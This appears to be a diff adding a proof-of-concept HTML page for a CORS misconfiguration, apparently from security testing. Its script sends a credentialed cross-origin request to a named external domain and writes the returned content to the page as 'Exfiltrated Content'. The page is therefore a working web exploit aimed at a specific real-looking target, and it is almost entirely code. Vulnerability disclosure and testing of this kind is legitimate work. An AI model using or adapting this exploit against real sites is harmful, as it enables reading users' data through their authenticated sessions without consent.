@@ -1,0 +1,41 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>CORS Exploit PoC - CLEAR</title>
+</head>
+<body>
+    <h1>CORS Metadata Exfiltration Test</h1>
+    <p>Attempting to read sensitive OAuth2 State and Session Metadata...</p>
+    
+    <div id="results" style="background: #eee; padding: 10px; border: 1px solid #ccc;">
+        Waiting for response...
+    </div>
+
+    <script>
+        // الtarget هو الدومين المصاب
+        const targetUrl = "https://dev-www.clearme.com/robots.txt";
+
+        fetch(targetUrl, {
+            method: 'GET',
+            mode: 'cors', // هنا نختبر الـ CORS
+            credentials: 'include' // إرسال الكوكيز (التي تسمح بها الثغرة)
+        })
+        .then(response => {
+            // محاولة قراءة الـ URL الذي تم التحويل إليه (Redirect)
+            // في حالة الـ CORS المفتوح، يمكننا رؤية تفاصيل الاستجابة
+            console.log("Response Status:", response.status);
+            document.getElementById('results').innerHTML = "Success! Status: " + response.status;
+            return response.text();
+        })
+        .then(data => {
+            // عرض محتوى الصفحة أو البيانات المسربة
+            console.log("Exfiltrated Data:", data);
+            document.getElementById('results').innerHTML += "<br><br><b>Exfiltrated Content:</b><br>" + data;
+        })
+        .catch(error => {
+            console.error("CORS Blocked or Error:", error);
+            document.getElementById('results').innerHTML = "Error: " + error;
+        });
+    </script>
+</body>
+</html>
